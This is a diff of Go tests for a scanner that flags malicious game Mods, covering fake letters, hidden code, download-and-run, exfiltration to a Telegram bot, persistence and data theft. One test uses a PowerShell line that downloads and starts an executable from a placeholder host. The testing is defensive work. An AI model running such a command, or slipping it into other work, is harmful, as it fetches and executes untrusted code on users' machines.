@@ -83,15 +83,43 @@ func TestFakeLetterButtonOpensDownload(t *testing.T) {
 	wantHit(t, r, RuleFakeLetter, High)
 }
 
-func TestHiddenCodeByNameAndBase64(t *testing.T) {
+// Hidden code is never a finding by itself: it marks the findings behind it. Here the
+// download is called by name and the address is base64.
+func TestHiddenCodeMarksFindings(t *testing.T) {
 	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecHidden")})
-	h := wantHit(t, r, RuleHiddenCode, High)
-	ev := strings.Join(h.Evidence, "\n")
-	if !strings.Contains(ev, "obfuscator marker") || !strings.Contains(ev, "by name") {
-		t.Fatalf("signs: %v", h.Evidence)
+	// bytes downloaded and loaded as code; the base64 string decodes to a Telegram bot address
+	for _, rule := range []string{RuleDownloadRun, RuleExfil} {
+		h := wantHit(t, r, rule, High)
+		if !h.Hidden {
+			t.Fatalf("%s not marked hidden: %+v", rule, h)
+		}
 	}
-	// the base64 string decodes to a Telegram bot address
-	wantHit(t, r, RuleExfil, High)
+}
+
+func TestPersistenceAcrossMethods(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecPersist")})
+	h := wantHit(t, r, RulePersistence, High)
+	if !strings.Contains(strings.Join(h.Evidence, "\n"), "Persist.Install") {
+		t.Fatalf("evidence %v", h.Evidence)
+	}
+}
+
+func TestTheftAcrossMethods(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecTheftsplit")})
+	h := wantHit(t, r, RuleDataTheft, High)
+	if !strings.Contains(strings.Join(h.Evidence, "\n"), "Sync.Run") {
+		t.Fatalf("evidence %v", h.Evidence)
+	}
+}
+
+// What clean Mods were seen doing is information: an obfuscator's marker with the network,
+// PowerShell started, a settings dialog button that starts a program, a numeric address, a
+// log upload, an invite in a dialog, programs and scripts in the folder.
+func TestNoisyCleanIsInformation(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecNoisy"), "Tools/tool.exe": pe(), "setup.ps1": []byte("dotnet build")})
+	if len(r.Hits) != 0 || r.Level != Info {
+		t.Fatalf("hits %+v level %q", r.Hits, r.Level)
+	}
 }
 
 func TestInjection(t *testing.T) {
@@ -145,7 +173,9 @@ func TestProgramFiles(t *testing.T) {
 	r = scan(t, map[string][]byte{"run.bat": []byte("powershell -c Invoke-WebRequest http://example.invalid/x -OutFile x.exe; start x.exe")})
 	wantHit(t, r, RulePrograms, High)
 	r = scan(t, map[string][]byte{"Tools/tool.exe": pe()})
-	wantHit(t, r, RulePrograms, Medium)
+	if len(r.Hits) != 0 {
+		t.Fatalf("a program alone is information: %+v", r.Hits)
+	}
 	// a renamed DLL backup and a plain build script are information
 	r = scan(t, map[string][]byte{"Assemblies/Mod.dll.old": pe(), "Assemblies/Mod.bak": pe(), ".vscode/build.bat": []byte("dotnet build")})
 	if len(r.Hits) != 0 {
@@ -165,8 +195,13 @@ func TestLetterTextInKeyed(t *testing.T) {
 		t.Fatalf("evidence %v texts %+v", h.Evidence, r.Texts)
 	}
 	// with code whose dialog buttons open links, the same text is high
-	r = scan(t, map[string][]byte{"Languages/English/Keyed/Mod.xml": keyed, "Assemblies/Mod.dll": fixture(t, "SecBenign")})
+	r = scan(t, map[string][]byte{"Languages/English/Keyed/Mod.xml": keyed, "Assemblies/Mod.dll": fixture(t, "SecNoisy")})
 	wantHit(t, r, RuleFakeLetter, High)
+	// lure words with a link to the Mod's own page are information
+	page := []byte(`<LanguageData><MyMod_LetterText>Update available: download it from https://steamcommunity.com/sharedfiles/filedetails/?id=1</MyMod_LetterText></LanguageData>`)
+	if r := scan(t, map[string][]byte{"Languages/English/Keyed/Mod.xml": page, "Assemblies/Mod.dll": fixture(t, "SecNoisy")}); len(r.Hits) != 0 {
+		t.Fatalf("hits %+v", r.Hits)
+	}
 }
 
 func TestModifiedCopySimilarity(t *testing.T) {
